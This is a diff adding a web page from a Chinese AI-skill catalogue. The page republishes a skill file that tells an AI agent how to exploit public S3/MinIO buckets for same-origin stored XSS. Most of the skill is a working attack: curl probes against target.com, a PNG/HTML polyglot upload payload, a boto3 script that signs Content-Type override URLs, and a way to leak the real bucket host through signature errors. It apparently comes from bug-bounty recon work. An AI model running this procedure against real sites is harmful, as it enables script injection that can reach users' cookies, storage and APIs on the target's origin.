@@ -1,0 +1,95 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Exploit public bucket Content-Type override for stored XSS on target origin.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>S3/MinIO Content-Type Override to Stored XSS · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>S3/MinIO Content-Type Override to Stored XSS</h1>
+<p class="lede">Exploit public bucket Content-Type override for stored XSS on target origin.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-s3-minio-content-type-xss-3c37ff51cd/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-s3-minio-content-type-xss-3c37ff51cd-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/s3-minio-content-type-xss/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/s3-minio-content-type-xss/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Exploit public cloud storage buckets (S3, MinIO, and compatible) by overriding the <code>Content-Type</code> response header via query parameters. When a target serves user-uploaded files from its own origin (e.g., <code>cdn.target.com</code> or <code>target.com/uploads/</code>), a successful override turns a stored HTML/JS payload into same-origin stored XSS — bypassing every upload-time validation the application performed.</p><h4>When to Use</h4><ul><li>Target serves user-uploaded files (images, avatars, attachments) from a public bucket.</li><li>Files are served under the target&#x27;s own domain or subdomain (not a random storage domain).</li><li>Upload validation appears solid (extension whitelist, magic byte check, forced Content-Type) — the override bypasses all of these at serve time, not upload time.</li><li>The bucket URL responds to <code>?response-content-type=</code> with a changed Content-Type.</li><li>The bucket returns an AWS SignatureDoesNotMatch error leaking the real bucket host and region.</li></ul><h4>Prerequisites</h4><ul><li><code>terminal</code> with curl and python3.</li><li>Identify at least one public object URL served from storage.</li><li>For S3 exploitation: your own AWS account credentials (free tier sufficient).</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Test if an object&#x27;s Content-Type can be overridden (MinIO and compatible)
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://cdn.target.com/uploads/avatar123.png?response-content-type=text/html&quot; | grep -i content-type
+
+# If you get &#x27;text/html&#x27;, the override works — proceed to exploitation
+# If you get &#x27;Request specific response headers cannot be used for anonymous GET requests&#x27;, it&#x27;s S3 — use signed URL approach</code></pre><h4>Quick Detection</h4><pre><code class="language-bash"># Test if an object&#x27;s Content-Type can be overridden (MinIO and compatible)
+curl --max-time 30 --connect-timeout 10 -skI &quot;https://cdn.target.com/uploads/avatar123.png?response-content-type=text/html&quot; | grep -i content-type
+
+# If you get &#x27;text/html&#x27;, the override works — proceed to exploitation
+# If you get &#x27;Request specific response headers cannot be used for anonymous GET requests&#x27;, it&#x27;s S3 — use signed URL approach</code></pre><h4>Procedure</h4><h5>Phase 1 — Identify Public Objects</h5><p>Find uploaded objects served publicly:</p><pre><code class="language-bash"># Check common upload paths
+for path in /uploads/ /media/ /static/uploads/ /cdn/ /files/ /assets/img/ /storage/; do
+  curl --max-time 30 --connect-timeout 10 -skI &quot;https://target.com${path}&quot; | grep -E &quot;HTTP|Content-Type|x-amz&quot;
+done
+
+# Look for S3/MinIO signatures in URLs
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://target.com/&quot; | grep -Po &#x27;(?:s3\.|amazonaws\.|minio|storage\.googleapis)[^&quot;&#x27;\&#x27;&#x27;\s]{5,60}&#x27;</code></pre><h5>Phase 2 — Test Content-Type Override</h5><p>Append the query parameter and check the response:</p><pre><code class="language-bash">OBJECT_URL=&quot;https://cdn.target.com/uploads/avatar123.png&quot;
+
+# Test override
+curl --max-time 30 --connect-timeout 10 -skI &quot;${OBJECT_URL}?response-content-type=text/html&quot; | grep -i content-type</code></pre><p><strong>Response interpretation:</strong></p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Response</th><th scope="col" style="text-align:left">Meaning</th><th scope="col" style="text-align:left">Action</th></tr></thead><tbody><tr><td style="text-align:left"><code>Content-Type: text/html</code></td><td style="text-align:left">MinIO or compatible — override works anonymously</td><td style="text-align:left">Go to Phase 3</td></tr><tr><td style="text-align:left"><code>Request specific response headers cannot be used for anonymous GET requests</code></td><td style="text-align:left">AWS S3 — override requires signed request</td><td style="text-align:left">Go to Phase 4</td></tr><tr><td style="text-align:left">No change in Content-Type</td><td style="text-align:left">Override not supported</td><td style="text-align:left">Check other query parameters or move on</td></tr></tbody></table></div><h5>Phase 3 — MinIO Exploitation (Anonymous Override)</h5><p>Upload a file containing an HTML/JS payload disguised as a valid image:</p><pre><code class="language-python"># Craft a polyglot file: valid PNG header + HTML payload
+payload = b&#x27;\x89PNG\r\n\x1a\n&#x27; + b&#x27;&lt;script&gt;alert(document.domain)&lt;/script&gt;&#x27;</code></pre><p>Upload through the application&#x27;s normal upload flow. The app validates the PNG header and accepts it. Then serve it:</p><pre><code class="language-bash"># The browser renders the file as HTML, executing the script
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://cdn.target.com/uploads/evil.png?response-content-type=text/html&quot;</code></pre><p>Additional MinIO override parameters to test:</p><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Parameter</th><th scope="col" style="text-align:left">Header Overridden</th></tr></thead><tbody><tr><td style="text-align:left"><code>response-content-type</code></td><td style="text-align:left"><code>Content-Type</code></td></tr><tr><td style="text-align:left"><code>response-content-disposition</code></td><td style="text-align:left"><code>Content-Disposition</code></td></tr><tr><td style="text-align:left"><code>response-cache-control</code></td><td style="text-align:left"><code>Cache-Control</code></td></tr><tr><td style="text-align:left"><code>response-content-encoding</code></td><td style="text-align:left"><code>Content-Encoding</code></td></tr><tr><td style="text-align:left"><code>response-content-language</code></td><td style="text-align:left"><code>Content-Language</code></td></tr></tbody></table></div><h5>Phase 4 — S3 Exploitation (Signed Override)</h5><p>S3 rejects anonymous overrides. Re-sign the request with your own AWS credentials:</p><pre><code class="language-python">import boto3
+from botocore.client import Config
+
+def generate_s3_xss_url(bucket, key, region, endpoint_url, content_type=&quot;text/html&quot;):
+    s3 = boto3.client(
+        &quot;s3&quot;,
+        region_name=region,
+        endpoint_url=endpoint_url,
+        config=Config(signature_version=&quot;s3v4&quot;, s3={&quot;addressing_style&quot;: &quot;virtual&quot;}),
+    )
+    url = s3.generate_presigned_url(
+        &quot;get_object&quot;,
+        Params={&quot;Bucket&quot;: bucket, &quot;Key&quot;: key, &quot;ResponseContentType&quot;: content_type},
+        ExpiresIn=3600,
+    )
+    return url
+
+# Usage: python3 s3_xss.py &lt;bucket&gt; &lt;key&gt; &lt;region&gt; &lt;endpoint&gt; [content-type]
+# Example: python3 s3_xss.py target-bucket uploads/avatar.png us-east-1 https://s3.us-east-1.amazonaws.com text/html</code></pre><p>If the bucket name is unknown, trigger a <code>SignatureDoesNotMatch</code> error by signing with a wrong host or region. The error response leaks the canonical request containing the real bucket host and region.</p><h5>Phase 5 — Verify Impact</h5><p>The XSS is same-origin only if the object URL is under the target&#x27;s domain. Verify:</p><pre><code class="language-bash"># Check if the object is served under the target&#x27;s origin
+echo &quot;$OBJECT_URL&quot; | grep -qE &quot;^https?://(www\.)?target\.com&quot; &amp;&amp; echo &quot;SAME-ORIGIN XSS&quot; || echo &quot;Cross-origin — lower impact&quot;
+
+# Confirm JavaScript execution context
+# The payload runs with access to cookies, localStorage, and API endpoints on the target&#x27;s origin</code></pre><h4>Pitfalls</h4><ul><li><strong>Cross-origin buckets have low impact.</strong> If the bucket is on <code>s3.amazonaws.com</code> or a random storage domain, the XSS executes in an isolated origin with no access to the target&#x27;s session.</li><li><strong>The override must be supported.</strong> Not all storage systems honor response override parameters. S3-compatible systems other than AWS/MinIO may use different parameter names.</li><li><strong>Upload validation still matters for payload delivery.</strong> The file must pass upload-time checks to reach the bucket. Use polyglot files that satisfy both the validator and the browser.</li><li><strong>The signed S3 URL expires.</strong> Generated presigned URLs have a configurable expiration. The XSS link stops working after expiry.</li><li><strong>CloudFront/CDN may cache the original Content-Type.</strong> If a CDN sits in front of the bucket, it may ignore query parameter overrides. Test both the CDN URL and the direct bucket URL.</li></ul><h4>Verification</h4><ol><li>Confirm the override works: <code>curl -skI &quot;${URL}?response-content-type=text/html&quot;</code> returns <code>Content-Type: text/html</code>.</li><li>Upload a test payload through the application&#x27;s normal upload flow.</li><li>Access the uploaded file with the override parameter in a browser — verify the JavaScript executes.</li><li>Confirm same-origin: the object URL shares the target&#x27;s domain (not a third-party storage domain).</li><li>Document the full chain: upload bypass technique → override parameter → same-origin XSS.</li></ol><hr><h4>Related Skills</h4><ul><li><strong><code>hunt-xss</code></strong> — General XSS detection methodology and bypass tables.</li><li><strong><code>hunt-cloud-misconfig</code></strong> — Public bucket discovery and cloud storage misconfigurations.</li><li><strong><code>hunt-firebase</code></strong> / <strong><code>hunt-supabase</code></strong> — Firebase/Supabase storage bucket exploitation.</li><li><strong><code>js-secrets-extraction</code></strong> — Finding bucket names and storage endpoints in JavaScript bundles.</li></ul></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/s3-minio-content-type-xss">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>s3-minio-content-type-xss</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 b7043f4941dd71f058ab22374644457eda1d908060c0a36c4fd0868442b076c7</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
